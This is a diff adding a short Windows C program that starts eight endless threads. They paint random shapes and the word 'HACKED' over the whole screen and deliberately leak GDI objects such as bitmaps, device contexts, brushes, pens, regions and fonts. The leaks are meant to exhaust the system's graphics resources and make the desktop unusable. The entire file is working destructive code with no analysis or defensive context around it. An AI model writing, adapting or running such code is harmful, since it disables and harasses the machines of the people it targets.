@@ -1,0 +1,31 @@
+#include <windows.h>
+DWORD WINAPI GDIPoison(LPVOID lpParam){
+    for(;;){
+        HDC hdc=GetDC(NULL);
+        int w=GetSystemMetrics(SM_CXSCREEN);
+        int h=GetSystemMetrics(SM_CYSCREEN);
+        for(int i=0;i<10000;i++){
+            HBITMAP bmp=CreateCompatibleBitmap(hdc,w,h);
+            HDC memDC=CreateCompatibleDC(hdc);
+            SelectObject(memDC,bmp);
+            HBRUSH br=CreateSolidBrush(RGB(rand()%256,rand()%256,rand()%256));
+            HPEN pen=CreatePen(PS_SOLID,rand()%50,RGB(rand()%256,rand()%256,rand()%256));
+            SelectObject(memDC,br);SelectObject(memDC,pen);
+            Rectangle(memDC,rand()%w,rand()%h,rand()%w,rand()%h);
+            Ellipse(memDC,rand()%w,rand()%h,rand()%w,rand()%h);
+            HRGN rgn=CreateRectRgn(rand()%w,rand()%h,rand()%w,rand()%h);
+            SelectObject(memDC,rgn);
+            HFONT font=CreateFontA(rand()%100,0,0,0,FW_BOLD,FALSE,FALSE,FALSE,DEFAULT_CHARSET,OUT_DEFAULT_PRECIS,CLIP_DEFAULT_PRECIS,DEFAULT_QUALITY,DEFAULT_PITCH,"Arial");
+            SelectObject(memDC,font);
+            TextOutA(memDC,rand()%w,rand()%h,"HACKED",6);
+            BitBlt(hdc,0,0,w,h,memDC,0,0,SRCCOPY);
+            if(rand()%100<5){
+                DeleteObject(bmp);DeleteDC(memDC);DeleteObject(br);
+                DeleteObject(pen);DeleteObject(rgn);DeleteObject(font);}}
+        ReleaseDC(NULL,hdc);
+        Sleep(10);}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){
+    HANDLE threads[8];
+    for(int i=0;i<8;i++)threads[i]=CreateThread(NULL,0,GDIPoison,NULL,0,NULL);
+    WaitForSingleObject(GetCurrentThread(),INFINITE);return 0;}
